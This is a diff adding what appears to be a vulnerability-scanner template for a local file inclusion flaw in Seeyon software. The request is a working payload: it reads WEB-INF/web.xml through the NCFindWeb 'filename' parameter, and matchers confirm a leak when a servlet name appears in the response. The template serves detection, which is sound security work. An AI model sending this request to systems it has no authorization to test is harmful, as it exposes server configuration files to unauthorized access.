@@ -1,0 +1,29 @@
+id: wooyun-2015-148227
+info:
+  name: Seeyon WooYun - Local File Inclusion
+  severity: high
+  tags:
+  - seeyon
+  - wooyun
+  - lfi
+  - zhiyuan
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/NCFindWeb?service=IPreAlertConfigService&filename=WEB-INF/web.xml'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    condition: or
+    words:
+    - <servlet-name>NCInvokerServlet</servlet-name>
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/xml
